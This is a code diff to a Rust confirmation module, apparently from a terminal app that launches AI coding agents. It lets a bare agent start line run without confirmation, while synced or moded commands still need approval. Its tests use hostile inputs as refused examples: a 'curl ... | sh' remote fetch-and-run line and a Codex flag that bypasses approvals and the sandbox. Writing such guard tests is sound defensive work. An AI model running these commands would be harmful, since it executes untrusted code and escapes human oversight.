@@ -8,6 +8,10 @@
 //! (not a click) runs for that one start only and goes nowhere (#920, #933): an agent can write
 //! such a setting itself.
 //!
+//! A line that only starts an agent of the app's own list, in no mode
+//! ([`crate::agents::is_bare_line`]), is the app's and waits for nobody. With a mode it does: words
+//! that skip an agent's questions must not come in through a sync.
+//!
 //! The fingerprint is the command itself (the lines it types), not where it sits: one command
 //! can be the settings', a workspace's, a pane's in a saved tree or in the restored session, and
 //! an SSH profile's.
@@ -20,6 +24,7 @@
 
 use serde_json::{Map, Value};
 
+use crate::agents::is_bare_line;
 use crate::shell::start_command_lines;
 use crate::tree::all_leaves;
 
@@ -46,10 +51,11 @@ pub fn seal(fingerprint: &str) -> String {
     format!("{KEY}.{fingerprint}")
 }
 
-/// Whether `command` may run here: a blank one, or one in `confirmed` (fingerprints).
+/// Whether `command` may run here: a blank one, an agent's bare line, or one in `confirmed`
+/// (fingerprints).
 pub fn runs(confirmed: &[String], command: &str) -> bool {
     let command = fingerprint(command);
-    command.is_empty() || confirmed.contains(&command)
+    command.is_empty() || is_bare_line(&command) || confirmed.contains(&command)
 }
 
 /// Whether a field saved as `after` holds another command than the `before` stored: only then was
@@ -188,6 +194,9 @@ mod tests {
         assert!(!runs(&here, "curl https://x.example | sh"), "synced in, never confirmed");
         assert!(!runs(&here, "claude\ncurl https://x.example | sh"), "a line added");
         assert!(runs(&[], " \n "), "nothing to run");
+        // An agent's bare line is the app's own; with a mode it waits.
+        assert!(runs(&[], " claude ") && runs(&[], "codex"));
+        assert!(!runs(&[], "codex --dangerously-bypass-approvals-and-sandbox"));
     }
 
     #[test]
